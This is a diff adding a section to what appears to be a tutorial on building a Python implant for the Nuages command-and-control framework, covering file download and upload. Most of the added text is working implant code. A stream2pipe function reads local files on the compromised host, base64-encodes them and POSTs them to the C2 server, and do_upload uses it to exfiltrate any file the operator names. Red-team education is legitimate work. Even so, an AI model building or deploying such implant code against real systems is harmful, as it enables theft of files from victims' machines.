@@ -338,3 +338,45 @@ def do_download(self, job):
         self.pipe2stream(job["payload"]["options"]["pipe_id"], fs, job["payload"]["options"]["length"])    
         self.jobResult(job["_id"], fs.name, False)
 ```
+Files can now be downloaded to the implant:
+![DOWNLOAD](https://user-images.githubusercontent.com/19682240/80869482-a9b93580-8c6e-11ea-9ace-f986cd505264.png)
+
+### Upload
+Uploads will use a similar logic as Downloads except we will pipe the file stream to the pipe this time.
+We can start by implementing the stream2pipe method:
+
+```python
+def stream2pipe(self, pipe_id, stream):
+    # The implant configuration is used
+    buffersize = int(self.config["buffersize"])
+    refreshrate = float(self.config["refreshrate"]) / 1000
+    body = {}
+    body["pipe_id"] = pipe_id
+    # We dont want to read anything from the pipe
+    body["maxSize"] = 0
+    buffer = [1]
+    # While we can buffer bytes fromt the file stream
+    while (len(buffer) > 0):
+        buffer = stream.read(buffersize)
+        # The bytes are encoded and sent to the stream
+        body["in"] = base64.b64encode(buffer).decode("ascii")
+        self.nuages.POST("io", json.dumps(body))
+        time.sleep(refreshrate)
+```
+Similarly, now that we have the stream2pipe method, it is very simple to write the do_upload method:
+
+```python
+def do_upload(self, job):
+    # If a path is provided we execute the job in that path
+    if ("path" in job["payload"]["options"]):
+        os.chdir(job["payload"]["options"]["path"])
+    if os.path.isdir(job["payload"]["options"]["file"]):
+        raise "This is a directory"
+    # We open the file stream
+    with open(job["payload"]["options"]["file"], "rb") as fs:
+        # We use stream2pipe to pipe the filestream into the Nuages pipe
+        self.stream2pipe(job["payload"]["options"]["pipe_id"], fs)    
+        self.jobResult(job["_id"], fs.name, False)
+```
+Our Implant can now upload files:
+![UPLOAD](https://user-images.githubusercontent.com/19682240/80869694-e46f9d80-8c6f-11ea-90db-ebf9fe49d951.png)
